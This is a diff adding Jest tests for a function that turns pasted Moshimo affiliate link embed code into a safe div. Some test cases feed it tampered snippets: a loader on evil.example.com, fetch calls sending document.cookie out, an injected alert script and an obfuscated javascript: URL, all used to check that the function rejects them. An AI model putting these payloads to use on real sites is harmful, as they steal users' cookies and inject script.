@@ -438,3 +438,109 @@ describe('takeOutImage', () => {
     expect(takeOutImage(html, '')).toEqual({ html, alt: '' });
   });
 });
+
+describe('formatRichText: もしもアフィリエイトのかんたんリンク', () => {
+  beforeEach(() => {
+    jest.spyOn(console, 'error').mockImplementation(() => {});
+    jest.spyOn(console, 'warn').mockImplementation(() => {});
+  });
+  afterEach(() => {
+    jest.restoreAllMocks();
+  });
+
+  const LOADER = '"//dn.msmstatic.com/site/cardlink/bundle.js?20220329"';
+  const build = (
+    opts: {
+      loader?: string;
+      before?: string;
+      extraScript?: boolean;
+      end?: boolean;
+      json?: string;
+      divId?: string;
+    } = {},
+  ) => {
+    const loader = opts.loader ?? LOADER;
+    const json =
+      opts.json ??
+      '{"n":"商品名","u":{"u":"https:\\/\\/www.amazon.co.jp\\/dp\\/B000000000"},"b_l":[{"id":1,"u_tx":"Amazon & 楽天 <b>"}],"eid":"ODbKa","s":"s"}';
+    return [
+      '<!-- START MoshimoAffiliateEasyLink -->',
+      '<script type="text/javascript">',
+      ...(opts.before ? [opts.before] : []),
+      '(function(b,c,f,g,a,d,e){b.MoshimoAffiliateObject=a;',
+      'b[a]=b[a]||function(){arguments.currentScript=c.currentScript',
+      '||c.scripts[c.scripts.length-2];(b[a].q=b[a].q||[]).push(arguments)};',
+      'c.getElementById(a)||(d=c.createElement(f),d.src=g,',
+      'd.id=a,e=c.getElementsByTagName("body")[0],e.appendChild(d))})',
+      `(window,document,"script",${loader},"msmaflink");`,
+      `msmaflink(${json});`,
+      '</script>',
+      ...(opts.extraScript ? ['<script type="text/javascript">alert(1);</script>'] : []),
+      `<div id="${opts.divId ?? 'msmaflink-ODbKa'}">リンク</div>`,
+      ...(opts.end === false ? [] : ['<!-- MoshimoAffiliateEasyLink END -->']),
+    ].join('\n');
+  };
+  const esc = (code: string) =>
+    code.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
+  const block = (code: string) => `<pre><code>${esc(code)}</code></pre>`;
+
+  it('正しいコードは div.easy-link になり、元のコードと完全一致する', () => {
+    const code = build();
+    const $ = cheerio.load(formatRichText(block(code)), null, false);
+
+    expect($('pre').length).toBe(0);
+    expect($('div.easy-link').length).toBe(1);
+    expect($('div.easy-link').attr('data-easy-link')).toBe(code);
+  });
+
+  it('前後に空白があっても START〜END の範囲だけを渡す', () => {
+    const code = build();
+    const $ = cheerio.load(formatRichText(block(`\n  ${code}\n\n`)), null, false);
+
+    expect($('div.easy-link').attr('data-easy-link')).toBe(code);
+  });
+
+  it('div で包まれたコードブロックは、包む要素ごと置き換える', () => {
+    const code = build();
+    const $ = cheerio.load(
+      formatRichText(`<div data-filename="a.html"><pre><code>${esc(code)}</code></pre></div>`),
+      null,
+      false,
+    );
+
+    expect($('div.easy-link').attr('data-easy-link')).toBe(code);
+    expect($('div.easy-link').parent().length).toBe(0);
+    expect($('pre').length).toBe(0);
+  });
+
+  it.each([
+    ['ローダーの URL が別ドメイン', { loader: '"//evil.example.com/bundle.js"' }],
+    ['ローダーの前にコードがある', { before: "fetch('//x/'+document.cookie);" }],
+    [
+      'ローダーの URL をコメントに隠して別のコードを書く',
+      {
+        before: 'fetch(document.cookie);/*"//dn.msmstatic.com/site/cardlink/bundle.js?20220329"*/',
+      },
+    ],
+    ['script が 2 つ', { extraScript: true }],
+    ['END コメントが無い', { end: false }],
+    ['JSON が壊れている', { json: '{"eid":"ODbKa",' }],
+    ['div の eid が一致しない', { divId: 'msmaflink-OTHER' }],
+    [
+      'JSON に javascript: の URL がある',
+      { json: '{"u":{"u":"java\\tscript:alert(1)"},"eid":"ODbKa"}', divId: 'msmaflink-ODbKa' },
+    ],
+  ])('変換しない: %s', (_name, opts) => {
+    const $ = cheerio.load(formatRichText(block(build(opts))), null, false);
+
+    expect($('div.easy-link').length).toBe(0);
+    expect($('pre code').length).toBe(1);
+  });
+
+  it('普通のコードブロックは今までどおりハイライトされる', () => {
+    const html = formatRichText('<pre><code class="language-javascript">const a = 1;</code></pre>');
+
+    expect(html).toContain('hljs-keyword');
+    expect(html).not.toContain('easy-link');
+  });
+});
